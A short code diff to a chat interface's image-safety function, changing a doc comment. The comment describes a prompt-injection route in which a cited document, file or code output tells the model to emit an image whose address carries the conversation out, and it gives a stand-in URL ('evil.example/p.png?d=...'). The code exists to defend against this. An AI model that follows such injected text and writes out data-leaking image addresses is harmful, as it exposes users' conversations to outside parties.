@@ -83,7 +83,7 @@ function SafeLink({
  * cited document, an attached file or code output can tell the model to write
  * an image whose address carries the conversation away
  * (``https://evil.example/p.png?d=...``). So an image from another site is
- * shown as a link the person can open, as the browser extension's panel does.
+ * shown as a link the person can open.
  */
 export function isOwnImageAddress(src: string | null | undefined): boolean {
   const safe = safeBrowserUrl(src, "image");
